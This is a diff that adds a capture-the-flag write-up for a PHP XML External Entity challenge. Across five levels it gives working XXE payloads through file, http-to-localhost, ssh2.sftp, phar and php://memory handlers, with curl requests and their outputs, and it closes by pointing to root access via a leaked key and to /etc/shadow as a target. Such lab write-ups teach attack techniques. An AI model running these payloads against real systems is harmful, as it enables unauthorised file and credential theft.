@@ -160,5 +160,207 @@ Payload:
 ]>
 <creds>
     <user>&xxe;</user>
-    <pass>admin</pass>
 </creds>
+
+=========================================================================================
+NOTE OF OTHERS:
+
+
+This target tries to demonstrate how you can utilize lesser known protocol (or stream) handlers into your XML External Entity (XXE) vulnerability payloads.
+
+Although the target uses PHP the basic ideas behind it can be applied to any operating system and platform.
+
+We hope that this target will make it clear that you can use more than just http://, https:// & file:// handlers. Depending on the system and the installed applications different types of handlers with their own rules may be available to you.
+
+The system has two ports, but the main challenge is at port 80/tcp through the available web interface.
+
+The page provides us with an XML example to be used for authentication
+
+<creds>
+    <user>My Username</user>
+    <pass>My Password</pass>
+</creds>
+
+1st Grade
+
+Starting at the 1st Grade perform the default request to get the authentication flag from the level
+
+$ curl -s -d @credentials.xml http://10.0.160.10/1stGrade/
+You have logged in as user My Username with password My Password ETSCTF_*REDUCTED*
+
+This grade allows only the use of the file:// URI handler So lets prepare out exploit for this level named level1.xml, with the following contents
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "file:///ETSCTF" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+Performing the request we get the second flag for this level
+
+$ curl -s -d @level1.xml http://10.0.160.10/1stGrade/
+You have logged in as user ETSCTF_*REDUCTED*
+ with password mypass ETSCTF_*REDUCTED*
+
+2nd Grade
+
+Perform the default request with the credentials.xml file we created at the start and we proceed in getting the second flag from this level.
+
+Registered wrappers for this level include:
+
+Array
+(
+    [0] => https
+    [1] => ftps
+    [2] => http
+    [3] => ftp
+)
+
+We have to perform a request to get the flag from http://10.0.160.10/2ndGrade/ETSCTF
+
+Trying to access the url directly provides us with 403 error so the first exploit I tried was the following
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "http://10.0.160.10/2ndGrade/ETSCTF" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+However trying this one out spits a lot of errors, but paying close attention we can see that is due to same 403 error
+
+$ curl -s -d @level2-bogus.xml http://10.0.160.10/2ndGrade/|grep loadXML
+<b>Warning</b>:  DOMDocument::loadXML(http://10.0.160.10/2ndGrade/ETSCTF):
+failed to open stream: HTTP request failed! HTTP/1.1 403 Forbidden
+
+So there seems to be some sort of block list on the web server allowing only specific source IP's. Another way that the very same URL can be accessed is by changing the server public IP with the localhost one 127.0.0.1 so lets adapt our exploit with this.
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "http://127.0.0.1/2ndGrade/ETSCTF" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+We perform the request with the new payload and we complete this level
+
+$ curl -s -d @level2.xml http://10.0.160.10/2ndGrade/
+You have logged in as user ETSCTF_*REDUCTED* with
+ password mypass ETSCTF_*REDUCTED*
+
+3rd Grade
+
+For this grade we need to exploit the appropriate ssh2 handler to grab the flag from /ETSCTF. Not all the handlers allow to grab the contents of a file.
+
+Array
+(
+    [0] => ssh2.shell
+    [1] => ssh2.exec
+    [2] => ssh2.tunnel
+    [3] => ssh2.scp
+    [4] => ssh2.sftp
+)
+
+    ssh2.shell spawns a shell but getting control of this shell is almost impossible through an XXE exploitation
+    ssh.exec executes a command, has the same problem as the one before
+    ssh2.tunnel this creates tunnels between ssh server and client, which is completely out of scope for our case
+    ssh.scp copies a file, we could use this in a two way exploitation maybe (eg upload payload to copy the file from server to us, but havent tried it)
+    ssh.sftp a similar service to ftp for ssh, this one provides the contents of the file if you provide the full path
+
+We adapt our exploit to use the sftp protocol to grab the file we want based on the provided details from the page
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM 'ssh2.sftp://3rdgrader:3rdgrader@127.0.0.1:22/ETSCTF' >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+We perform our request and we get the second flag
+
+curl -s -d @level3.xml http://10.0.160.10/3rdGrade/
+You have logged in as user ETSCTF_*REDUCTED*
+ with password mypass ETSCTF_*REDUCTED*
+
+If you get errors from the request dont be too quick to dismiss the output returned. Somewhere among the errors you will get the answer, assuming your payload is correct.
+4th Grade
+
+Register wrappers for this level are
+
+(
+    [0] => phar
+)
+
+We need to read the contents of the ETSCTF file located into an archive at /tmp/ETSCTF-10.10.0.110.tar.
+
+We adapt our payload as such
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "phar://tmp/ETSCTF-10.10.0.110.tar/ETSCTF" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+Performing the final request
+
+$ curl -s -d @level4.xml http://10.0.160.10/4thGrade/
+You have logged in... blah blah blah
+
+5th Grade
+
+Registered protocol handlers
+
+(
+    [0] => memory
+    [1] => temp
+    [2] => fd/375
+)
+
+In this level presents some internal protocol handlers for PHP and all of them provide a flag.
+
+The payload for the php://memory:
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "php://memory" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+The payload for php://temp:
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "php://temp" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+The payload for php://fd/375:
+
+<?xml version="1.0" encoding="ISO-8859-1"?>
+<!DOCTYPE foo [ <!ELEMENT foo ANY >
+<!ENTITY xxe SYSTEM "php://fd/375" >]>
+<creds>
+    <user>&xxe;</user>
+    <pass>mypass</pass>
+</creds>
+
+Performing the php://memory request returns an RSA private key along with some flags. Save the key and use it to connect as root.
+
+Grab the rest of the flags and get your headshot.
+
+    /root/ETSCTF*
+    /etc/passwd & /etc/shadow
+    /proc/1/environ
+    /var/www/class5/allowed.php
+
